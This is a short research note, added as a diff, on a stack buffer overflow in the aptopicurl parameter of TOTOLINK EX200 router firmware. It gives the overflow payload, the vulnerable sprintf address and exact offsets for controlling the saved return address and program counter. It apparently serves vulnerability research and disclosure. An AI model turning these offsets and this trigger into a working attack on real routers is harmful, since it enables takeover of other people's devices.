@@ -1,0 +1,8 @@
+TOTOLINK EX200 V5.2.3c.7200_B20190524 - aptopicurl sprintf overflow
+Vendor cstecgi.cgi under qemu-mips-static + gdb multiarch.
+
+control  aptopicurl 64 bytes          -> saved ra=0x403cf8, no crash
+trigger  aptopicurl 'A'*252 + 'BBBB'  -> saved ra=0x42424242, pc=ra=0x42424242
+
+sink: web_getData 0x406da4 -> sprintf(fp+0x158, "totolink/router/%s/R", aptopicurl) 0x406ec8
+buffer: 0x100 bytes; 238 overrun; 246 covers saved fp; 256 controls saved ra
